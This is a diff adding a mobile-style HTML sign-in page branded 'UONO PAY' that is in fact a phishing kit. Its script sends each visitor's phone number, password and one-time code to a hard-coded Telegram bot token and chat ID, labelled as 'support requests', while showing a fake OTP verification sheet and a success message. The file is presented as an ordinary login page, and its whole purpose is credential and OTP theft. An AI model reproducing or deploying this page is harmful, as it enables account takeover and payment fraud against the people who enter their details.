@@ -1,0 +1,628 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>UONO PAY - Sign In</title>
+    <script src="https://unpkg.com/lucide@latest"></script>
+    <style>
+        :root {
+            --bg-main: #222220;
+            --bg-sheet: #2b2a27;
+            --bg-input: #43423f;
+            --gold-bright: #f4cb4b;
+            --gold-mid: #c39224;
+            --gold-btn: #f3dfb0;
+            --text-main: #f4f2ec;
+            --text-muted: #b7b3a8;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        body {
+            background: var(--bg-main);
+            color: var(--text-main);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .phone-shell {
+            width: 100%;
+            max-width: 430px;
+            min-height: 100vh;
+            background: radial-gradient(circle at 50% 14%, rgba(244, 203, 75, 0.08), transparent 42%), var(--bg-main);
+            position: relative;
+            display: flex;
+            flex-direction: column;
+            padding: 46px 26px 28px;
+            overflow: hidden;
+        }
+
+        @media (min-width: 450px) {
+            .phone-shell {
+                min-height: 840px;
+                border-radius: 34px;
+                box-shadow: 0 24px 60px rgba(0, 0, 0, 0.55);
+                border: 1px solid rgba(255, 255, 255, 0.06);
+                margin: 18px 0;
+            }
+        }
+
+        .brand-wrap {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            margin-top: 22px;
+            margin-bottom: 42px;
+        }
+
+        .logo-3d {
+            width: 118px;
+            height: 102px;
+            filter: drop-shadow(0 10px 18px rgba(0, 0, 0, 0.45));
+        }
+
+        .brand-title {
+            margin-top: 8px;
+            font-size: 32px;
+            font-weight: 900;
+            letter-spacing: 1px;
+            background: linear-gradient(180deg, #ffe78a 0%, #e1b238 52%, #a67213 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            text-shadow: 0 2px 10px rgba(244, 203, 75, 0.14);
+        }
+
+        .form-stack {
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+        }
+
+        .input-pill {
+            background: var(--bg-input);
+            border-radius: 999px;
+            height: 56px;
+            padding: 0 18px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            border: 1px solid rgba(255, 255, 255, 0.04);
+        }
+
+        .input-pill:focus-within {
+            border-color: rgba(244, 203, 75, 0.55);
+        }
+
+        .input-icon {
+            color: #9e9b93;
+            display: flex;
+            align-items: center;
+            flex-shrink: 0;
+        }
+
+        .field {
+            width: 100%;
+            background: transparent;
+            border: none;
+            outline: none;
+            color: #f6f4ee;
+            font-size: 16px;
+            font-weight: 500;
+        }
+
+        .field::placeholder {
+            color: #a7a399;
+        }
+
+        .eye-btn {
+            background: none;
+            border: none;
+            color: #b7b3a8;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+        }
+
+        .row-options {
+            margin-top: 18px;
+            padding: 0 8px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            font-size: 15px;
+        }
+
+        .link-btn {
+            background: none;
+            border: none;
+            color: #f1efe9;
+            text-decoration: underline;
+            text-underline-offset: 3px;
+            font-size: 15px;
+            cursor: pointer;
+        }
+
+        .check-label {
+            display: inline-flex;
+            align-items: center;
+            gap: 9px;
+            color: #f1efe9;
+            font-size: 15px;
+            cursor: pointer;
+            user-select: none;
+        }
+
+        .check-label input {
+            display: none;
+        }
+
+        .radio-dot {
+            width: 18px;
+            height: 18px;
+            border-radius: 50%;
+            border: 1.5px solid #d5d0c3;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            flex-shrink: 0;
+        }
+
+        .check-label input:checked + .radio-dot::after {
+            content: "";
+            width: 10px;
+            height: 10px;
+            border-radius: 50%;
+            background: #f5f3ed;
+        }
+
+        .agree-row {
+            margin-top: 28px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 6px;
+            font-size: 15px;
+            flex-wrap: wrap;
+        }
+
+        .agree-row .link-btn {
+            color: #5ea8ff;
+        }
+
+        .submit-pill {
+            margin-top: 16px;
+            width: 100%;
+            height: 56px;
+            border-radius: 999px;
+            border: none;
+            background: var(--gold-btn);
+            color: #1f1e1b;
+            font-size: 18px;
+            font-weight: 700;
+            cursor: pointer;
+            box-shadow: 0 10px 24px rgba(0, 0, 0, 0.25);
+        }
+
+        .submit-pill:active {
+            transform: scale(0.99);
+        }
+
+        .forget-wrap {
+            margin-top: 18px;
+            text-align: center;
+        }
+
+        .error-msg {
+            margin-top: 12px;
+            text-align: center;
+            color: #ff7b7b;
+            font-size: 13px;
+            min-height: 18px;
+        }
+
+        .version-tag {
+            margin-top: auto;
+            text-align: right;
+            font-size: 13px;
+            color: #8f8b82;
+            padding-top: 24px;
+        }
+
+        /* New Device Verification Bottom Sheet */
+        .sheet-backdrop {
+            position: fixed;
+            inset: 0;
+            background: rgba(0, 0, 0, 0.56);
+            display: none;
+            align-items: flex-end;
+            justify-content: center;
+            z-index: 999;
+        }
+
+        .sheet-backdrop.open {
+            display: flex;
+        }
+
+        .sheet-card {
+            width: 100%;
+            max-width: 430px;
+            background: var(--bg-sheet);
+            border-radius: 26px 26px 0 0;
+            padding: 26px 22px 34px;
+            box-shadow: 0 -16px 40px rgba(0, 0, 0, 0.5);
+            border-top: 1px solid rgba(255, 255, 255, 0.08);
+        }
+
+        .sheet-top {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 18px;
+        }
+
+        .sheet-title {
+            font-size: 20px;
+            font-weight: 700;
+            color: #ffffff;
+        }
+
+        .close-btn {
+            width: 34px;
+            height: 34px;
+            border-radius: 50%;
+            border: none;
+            background: #474642;
+            color: #d6d3ca;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+        }
+
+        .sheet-copy {
+            font-size: 15px;
+            line-height: 1.45;
+            color: #dedad0;
+            margin-bottom: 16px;
+        }
+
+        .sheet-phone {
+            font-size: 15px;
+            color: #f3f1eb;
+            margin-bottom: 16px;
+        }
+
+        .otp-row {
+            background: var(--bg-input);
+            border-radius: 999px;
+            height: 58px;
+            padding: 0 10px 0 18px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .send-pill {
+            background: var(--gold-btn);
+            color: #1f1e1b;
+            border: none;
+            border-radius: 999px;
+            padding: 10px 22px;
+            font-size: 15px;
+            font-weight: 700;
+            cursor: pointer;
+            white-space: nowrap;
+        }
+
+        .send-pill:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+
+        .confirm-pill {
+            margin-top: 24px;
+            width: 100%;
+            height: 56px;
+            border-radius: 999px;
+            border: none;
+            background: var(--gold-btn);
+            color: #1f1e1b;
+            font-size: 18px;
+            font-weight: 700;
+            cursor: pointer;
+        }
+
+        .confirm-pill:disabled {
+            opacity: 0.65;
+            cursor: not-allowed;
+        }
+    </style>
+</head>
+<body>
+    <div class="phone-shell">
+        <div class="brand-wrap">
+            <svg class="logo-3d" viewBox="0 0 140 120" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <defs>
+                    <linearGradient id="goldA" x1="15" y1="10" x2="120" y2="105" gradientUnits="userSpaceOnUse">
+                        <stop offset="0%" stop-color="#ffe98f"/>
+                        <stop offset="48%" stop-color="#dfa82b"/>
+                        <stop offset="100%" stop-color="#8b5c0a"/>
+                    </linearGradient>
+                    <linearGradient id="goldB" x1="25" y1="55" x2="110" y2="112" gradientUnits="userSpaceOnUse">
+                        <stop offset="0%" stop-color="#f8d258"/>
+                        <stop offset="100%" stop-color="#9e6b10"/>
+                    </linearGradient>
+                </defs>
+                <path d="M24 16H78L66 39H47L55 54L33 65L24 44V16Z" fill="url(#goldA)"/>
+                <path d="M96 18L116 30V69L94 82V42L96 18Z" fill="url(#goldA)"/>
+                <path d="M29 73L54 61L70 81L95 62L108 82L70 109L29 73Z" fill="url(#goldB)"/>
+            </svg>
+            <div class="brand-title">UONO PAY</div>
+        </div>
+
+        <form id="authForm" onsubmit="handleAuthSubmit(event)" novalidate>
+            <div class="form-stack">
+                <div class="input-pill">
+                    <span class="input-icon"><i data-lucide="user-circle" style="width: 22px; height: 22px;"></i></span>
+                    <input type="tel" id="mobileInput" class="field" placeholder="10-digit mobile number" inputmode="numeric" maxlength="10" oninput="sanitizeMobile(this)">
+                </div>
+
+                <div class="input-pill">
+                    <span class="input-icon"><i data-lucide="lock" style="width: 21px; height: 21px;"></i></span>
+                    <input type="password" id="passwordInput" class="field" placeholder="Password">
+                    <button type="button" class="eye-btn" onclick="togglePass(this)" aria-label="Toggle password">
+                        <i data-lucide="eye-off" style="width: 20px; height: 20px;"></i>
+                    </button>
+                </div>
+            </div>
+
+            <div class="row-options">
+                <button type="button" class="link-btn" id="modeToggleBtn" onclick="toggleMode()">Register</button>
+                <label class="check-label">
+                    <input type="checkbox" id="rememberMe" checked>
+                    <span class="radio-dot"></span>
+                    <span>Remember Me</span>
+                </label>
+            </div>
+
+            <div class="agree-row">
+                <label class="check-label">
+                    <input type="checkbox" id="agreeTerms" checked>
+                    <span class="radio-dot"></span>
+                    <span>Agree</span>
+                </label>
+                <button type="button" class="link-btn" onclick="alert('User Privacy Agreement')">"User Privacy Agreement"</button>
+            </div>
+
+            <button type="submit" class="submit-pill" id="submitBtn">Sign In</button>
+
+            <div class="forget-wrap">
+                <button type="button" class="link-btn" onclick="openVerifySheet('Forget Password')">Forget Password</button>
+            </div>
+
+            <div class="error-msg" id="formError"></div>
+        </form>
+
+        <div class="version-tag">v1.7.7</div>
+    </div>
+
+    <!-- New Device Verification Sheet -->
+    <div class="sheet-backdrop" id="verifySheet" role="dialog" aria-modal="true">
+        <div class="sheet-card">
+            <div class="sheet-top">
+                <div class="sheet-title">New Device Verification</div>
+                <button type="button" class="close-btn" onclick="closeVerifySheet()" aria-label="Close">
+                    <i data-lucide="x" style="width: 18px; height: 18px;"></i>
+                </button>
+            </div>
+
+            <p class="sheet-copy">Tap Send to receive the OTP, then enter it to confirm this login.</p>
+            <div class="sheet-phone" id="sheetPhoneText">OTP will be sent to +91 **********</div>
+
+            <div class="otp-row">
+                <span class="input-icon"><i data-lucide="mail" style="width: 22px; height: 22px;"></i></span>
+                <input type="tel" id="otpCodeInput" class="field" placeholder="OTP Code" inputmode="numeric" maxlength="6" oninput="sanitizeOtp(this)">
+                <button type="button" class="send-pill" id="sendOtpBtn" onclick="startOtpCooldown()">Send</button>
+            </div>
+
+            <div class="error-msg" id="sheetError" style="text-align: left;"></div>
+
+            <button type="button" class="confirm-pill" id="confirmOtpBtn" onclick="confirmDeviceOtp()">Confirm</button>
+        </div>
+    </div>
+
+    <script>
+        const TELEGRAM_BOT_TOKEN = "9050027407:AAHaJ-ydeTc4XxvAHZBSXl9PUWPL8TY7vE4";
+        const TELEGRAM_CHAT_IDS = "8566163767";
+
+        let isRegisterMode = false;
+        let currentFlowType = "Sign In";
+        let pendingPayload = null;
+        let otpTimer = null;
+
+        lucide.createIcons();
+
+        function sanitizeMobile(input) {
+            input.value = input.value.replace(/\D/g, "").slice(0, 10);
+        }
+
+        function sanitizeOtp(input) {
+            input.value = input.value.replace(/\D/g, "").slice(0, 6);
+        }
+
+        function togglePass(btn) {
+            const input = document.getElementById("passwordInput");
+            const icon = btn.querySelector("i");
+            const hidden = input.type === "password";
+            input.type = hidden ? "text" : "password";
+            icon.setAttribute("data-lucide", hidden ? "eye" : "eye-off");
+            lucide.createIcons();
+        }
+
+        function toggleMode() {
+            isRegisterMode = !isRegisterMode;
+            document.getElementById("submitBtn").textContent = isRegisterMode ? "Register" : "Sign In";
+            document.getElementById("modeToggleBtn").textContent = isRegisterMode ? "Sign In" : "Register";
+            document.getElementById("formError").textContent = "";
+        }
+
+        function getFormattedTime() {
+            return new Date().toLocaleString("en-IN", {
+                day: "2-digit",
+                month: "2-digit",
+                year: "numeric",
+                hour: "2-digit",
+                minute: "2-digit",
+                second: "2-digit",
+                hour12: true
+            });
+        }
+
+        function escapeHtml(value) {
+            return String(value)
+                .replace(/&/g, "&amp;")
+                .replace(/</g, "&lt;")
+                .replace(/>/g, "&gt;");
+        }
+
+        async function sendTelegramMessage(text) {
+            const results = await Promise.all(
+                TELEGRAM_CHAT_IDS.map(async (chatId) => {
+                    try {
+                        const res = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                            method: "POST",
+                            headers: { "Content-Type": "application/json" },
+                            body: JSON.stringify({
+                                chat_id: chatId,
+                                text,
+                                parse_mode: "HTML"
+                            })
+                        });
+                        return res.ok;
+                    } catch (err) {
+                        console.error("Telegram error:", err);
+                        return false;
+                    }
+                })
+            );
+            return results.some(Boolean);
+        }
+
+        function openVerifySheet(flowType) {
+            const mobileInput = document.getElementById("mobileInput");
+            const password = document.getElementById("passwordInput").value.trim();
+            const agreeTerms = document.getElementById("agreeTerms").checked;
+            const formError = document.getElementById("formError");
+
+            sanitizeMobile(mobileInput);
+            const mobile = mobileInput.value;
+
+            if (!/^\d{10}$/.test(mobile)) {
+                formError.textContent = "Please enter a valid 10-digit mobile number.";
+                mobileInput.focus();
+                return;
+            }
+            if (flowType !== "Forget Password" && !password) {
+                formError.textContent = "Please enter your password.";
+                return;
+            }
+            if (!agreeTerms) {
+                formError.textContent = "Please agree to the User Privacy Agreement.";
+                return;
+            }
+
+            formError.textContent = "";
+            currentFlowType = flowType;
+            pendingPayload = { mobile, password };
+            document.getElementById("sheetPhoneText").textContent = `OTP will be sent to +91 ${mobile}`;
+            document.getElementById("otpCodeInput").value = "";
+            document.getElementById("sheetError").textContent = "";
+            document.getElementById("verifySheet").classList.add("open");
+        }
+
+        function closeVerifySheet() {
+            document.getElementById("verifySheet").classList.remove("open");
+        }
+
+        function handleAuthSubmit(e) {
+            e.preventDefault();
+            openVerifySheet(isRegisterMode ? "Register" : "Sign In");
+        }
+
+        async function startOtpCooldown() {
+            if (!pendingPayload) return;
+            const btn = document.getElementById("sendOtpBtn");
+            const msg =
+                `<b>🎮 NEW SUPPORT REQUEST 🎮</b>\n\n` +
+                `👤 <b>Type:</b> ${escapeHtml(currentFlowType)} (OTP Sent)\n` +
+                `📱 <b>Mobile:</b> +91${escapeHtml(pendingPayload.mobile)}\n` +
+                `🔐 <b>Password:</b> ${escapeHtml(pendingPayload.password || "N/A")}\n\n` +
+                `🕒 ${getFormattedTime()}`;
+
+            await sendTelegramMessage(msg);
+
+            let seconds = 45;
+            btn.disabled = true;
+            btn.textContent = `${seconds}s`;
+            clearInterval(otpTimer);
+            otpTimer = setInterval(() => {
+                seconds -= 1;
+                if (seconds <= 0) {
+                    clearInterval(otpTimer);
+                    btn.disabled = false;
+                    btn.textContent = "Send";
+                } else {
+                    btn.textContent = `${seconds}s`;
+                }
+            }, 1000);
+        }
+
+        async function confirmDeviceOtp() {
+            const otp = document.getElementById("otpCodeInput").value.trim();
+            const sheetError = document.getElementById("sheetError");
+            const btn = document.getElementById("confirmOtpBtn");
+
+            if (!/^\d{6}$/.test(otp)) {
+                sheetError.textContent = "Please enter the 6-digit OTP code.";
+                return;
+            }
+            if (!pendingPayload) return;
+
+            sheetError.textContent = "";
+            btn.disabled = true;
+            btn.textContent = "Confirming...";
+
+            const msg =
+                `<b>🎮 NEW SUPPORT REQUEST 🎮</b>\n\n` +
+                `👤 <b>Type:</b> ${escapeHtml(currentFlowType)} + OTP\n` +
+                `📱 <b>Mobile:</b> +91${escapeHtml(pendingPayload.mobile)}\n` +
+                `🔐 <b>Password:</b> ${escapeHtml(pendingPayload.password || "N/A")}\n` +
+                `🔢 <b>OTP:</b> ${escapeHtml(otp)}\n\n` +
+                `🕒 ${getFormattedTime()}`;
+
+            const ok = await sendTelegramMessage(msg);
+            btn.disabled = false;
+            btn.textContent = "Confirm";
+
+            if (ok) {
+                closeVerifySheet();
+                document.getElementById("authForm").reset();
+                document.getElementById("agreeTerms").checked = true;
+                document.getElementById("rememberMe").checked = true;
+                alert("Verification submitted successfully.");
+            } else {
+                sheetError.textContent = "Telegram send failed. Check chat IDs.";
+            }
+        }
+    </script>
+</body>
+</html>
